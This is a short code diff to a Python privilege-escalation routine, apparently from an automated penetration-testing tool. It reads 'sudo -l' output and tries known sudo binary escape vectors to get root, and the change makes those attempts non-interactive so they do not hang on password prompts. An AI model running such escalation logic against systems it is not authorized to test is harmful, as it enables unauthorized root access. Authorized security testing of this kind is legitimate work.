@@ -153,9 +153,13 @@ def _sudo_binaries(sudo_l: str) -> Tuple[bool, List[str]]:
 def try_privesc(sh: Shell, audit: Optional[Callable[[str, str], None]] = None
                 ) -> Optional[Escalation]:
     """Read `sudo -l` for the current shell user and attempt a known vector."""
-    sudo_l = sh.run("sudo -n -l 2>/dev/null || sudo -l")
+    # strictly non-interactive: `sudo -l` on a user who isn't NOPASSWD prompts
+    # for their password and BLOCKS on the PTY, swallowing whatever we send next
+    # (e.g. the `su` hop) as the password and desyncing the channel. `sudo -n`
+    # never prompts — it lists NOPASSWD entries or fails cleanly.
+    sudo_l = sh.run("sudo -n -l 2>&1")
     if audit:
-        audit(sh.user, "sudo -l")
+        audit(sh.user, "sudo -n -l")
     full, bins = _sudo_binaries(sudo_l)
     if full:
         out = sh.run("sudo -n id")
@@ -166,10 +170,11 @@ def try_privesc(sh: Shell, audit: Optional[Callable[[str, str], None]] = None
         if vec is None:
             continue
         kind, payload, escape = vec
+        # -n on the vector too, so a non-NOPASSWD binary can't hang on a prompt
         if kind == "pager":
-            out = sh.run_pager("sudo " + payload, escape)
+            out = sh.run_pager("sudo -n " + payload, escape)
         else:
-            out = sh.run("sudo " + payload)
+            out = sh.run("sudo -n " + payload)
         if audit:
             audit(sh.user, f"sudo {b} (privesc attempt)")
         if _UID0.search(out):
